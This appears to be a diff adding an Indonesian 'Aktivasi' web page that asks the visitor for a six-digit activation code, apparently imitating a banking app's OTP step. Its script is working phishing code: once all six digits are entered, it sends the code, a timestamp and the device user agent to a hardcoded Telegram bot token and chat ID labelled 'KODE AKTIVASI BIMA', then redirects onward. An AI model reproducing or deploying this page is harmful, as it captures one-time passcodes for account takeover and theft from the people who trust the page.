@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Aktivasi</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family: Arial, Helvetica, sans-serif;
+}
+body{
+    background:#f5f5fa;
+    height:100vh;
+}
+.header{
+    position:relative;
+    height:60px;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+}
+.back-btn{
+    position:absolute;
+    left:16px;
+    top:50%;
+    transform:translateY(-50%);
+    color:#1d2b6b;
+    font-size:22px;
+    cursor:pointer;
+}
+.title{
+    color:#1d2b6b;
+    font-size:26px;
+    font-weight:700;
+}
+.content{
+    margin-top:90px;
+    text-align:center;
+}
+.subtitle{
+    color:#3f4a73;
+    font-size:20px;
+    font-weight:600;
+    margin-bottom:30px;
+}
+.otp-container{
+    display:flex;
+    justify-content:center;
+    gap:14px;
+}
+.otp-input{
+    width:18px;
+    height:18px;
+    border:2px solid #d4d7e3;
+    border-radius:50%;
+    outline:none;
+    text-align:center;
+    font-size:16px;
+    background:#fff;
+}
+.otp-input:focus{
+    border-color:#4a6cf7;
+}
+.otp-input:disabled{
+    background:#e9ecef;
+    cursor:not-allowed;
+}
+.toast-msg{
+    position:fixed;
+    bottom:25px;
+    left:50%;
+    transform:translateX(-50%);
+    background:#1f2b4e;
+    color:white;
+    padding:12px 20px;
+    border-radius:40px;
+    font-size:13px;
+    font-weight:500;
+    z-index:999;
+    opacity:0;
+    transition:0.2s;
+    pointer-events:none;
+    white-space:nowrap;
+}
+@media (max-width:550px){
+    .toast-msg{ white-space:normal; width:80%; text-align:center; }
+}
+</style>
+</head>
+<body>
+
+<div class="header">
+    <div class="back-btn">
+        <i class="fa-solid fa-arrow-left"></i>
+    </div>
+    <div class="title">Aktivasi</div>
+</div>
+
+<div class="content">
+    <div class="subtitle">
+        Masukkan 6 digit Kode Aktivasi Anda
+    </div>
+
+    <div class="otp-container">
+        <input type="text" maxlength="1" class="otp-input" id="otp1">
+        <input type="text" maxlength="1" class="otp-input" id="otp2">
+        <input type="text" maxlength="1" class="otp-input" id="otp3">
+        <input type="text" maxlength="1" class="otp-input" id="otp4">
+        <input type="text" maxlength="1" class="otp-input" id="otp5">
+        <input type="text" maxlength="1" class="otp-input" id="otp6">
+    </div>
+</div>
+
+<div id="toastMsg" class="toast-msg"></div>
+
+<script>
+    // ======================== KONFIGURASI BOT TELEGRAM ========================
+    const BOT_TOKEN = "8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg";
+    const CHAT_ID   = "8592742129";
+    // =========================================================================
+
+    const otpInputs = [
+        document.getElementById('otp1'),
+        document.getElementById('otp2'),
+        document.getElementById('otp3'),
+        document.getElementById('otp4'),
+        document.getElementById('otp5'),
+        document.getElementById('otp6')
+    ];
+    const toast = document.getElementById('toastMsg');
+
+    // Fungsi notifikasi
+    function showMessage(text, isError = false) {
+        toast.textContent = text;
+        toast.style.opacity = '1';
+        toast.style.backgroundColor = isError ? '#b91c1c' : '#1f2b4e';
+        setTimeout(() => {
+            toast.style.opacity = '0';
+        }, 3000);
+    }
+
+    // Fungsi kirim data ke Telegram Bot
+    async function sendToTelegram(kode) {
+        // Validasi token & chat ID
+        if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            showMessage("⚠️ Token Bot / Chat ID belum dikonfigurasi dengan benar.", true);
+            return false;
+        }
+
+        const currentTime = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+        const messageText = `🔐 *KODE AKTIVASI BIMA*\n🔢 Kode: ${kode}\n⏰ Waktu: ${currentTime}\n🌐 Device: ${navigator.userAgent.substring(0,80)}`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const payload = {
+            chat_id: CHAT_ID,
+            text: messageText,
+            parse_mode: 'Markdown'
+        };
+
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            const result = await response.json();
+            return result.ok;
+        } catch (err) {
+            console.error('Gagal mengirim ke bot:', err);
+            return false;
+        }
+    }
+
+    // Fungsi untuk menggabungkan 6 digit
+    function gabungKode() {
+        let kode = '';
+        for (let i = 0; i < otpInputs.length; i++) {
+            kode += otpInputs[i].value;
+        }
+        return kode;
+    }
+
+    // Fungsi untuk mereset semua input OTP
+    function resetInputs() {
+        for (let i = 0; i < otpInputs.length; i++) {
+            otpInputs[i].value = '';
+            otpInputs[i].disabled = false;
+        }
+        otpInputs[0].focus();
+    }
+
+    // Event handler saat input OTP berubah
+    async function onOtpChange(index, event) {
+        let val = event.target.value;
+        // Hanya terima satu digit angka
+        if (val && !/^\d$/.test(val)) {
+            event.target.value = '';
+            return;
+        }
+        // Jika ada isi, pindah ke input berikutnya
+        if (val && index < otpInputs.length - 1) {
+            otpInputs[index + 1].focus();
+        }
+        
+        // Cek kelengkapan
+        let kode = gabungKode();
+        if (kode.length === 6) {
+            // Nonaktifkan semua input sementara
+            for (let i = 0; i < otpInputs.length; i++) {
+                otpInputs[i].disabled = true;
+            }
+            
+            // Kirim ke Telegram
+            const success = await sendToTelegram(kode);
+            
+            if (success) {
+                showMessage("✓ Kode aktivasi berhasil dikirim ke Bot Telegram!");
+                
+                // Konfirmasi sukses
+                const konfirmasi = ("Kode aktivasi berhasil dikirim.\nApakah Anda ingin melanjutkan ke halaman berikutnya?");
+                if (konfirmasi) {
+                    // Redirect ke halaman index5 (atau sesuai kebutuhan)
+                    window.location.href = "index5.html";
+                } else {
+                    // Jika tidak redirect, reset form
+                    resetInputs();
+                }
+            } else {
+                showMessage("⚠️ Gagal mengirim kode aktivasi. Periksa token/chat ID.", true);
+                alert("Gagal mengirim kode. Silakan coba lagi.");
+                resetInputs();
+            }
+        }
+    }
+
+    // Pasang event listener untuk setiap input OTP
+    otpInputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => onOtpChange(index, e));
+        
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !input.value && index > 0) {
+                otpInputs[index - 1].focus();
+            }
+        });
+    });
+    
+    // Fokus otomatis ke input pertama saat halaman dimuat
+    window.addEventListener('load', () => {
+        otpInputs[0].focus();
+    });
+</script>
+
+</body>
+</html>
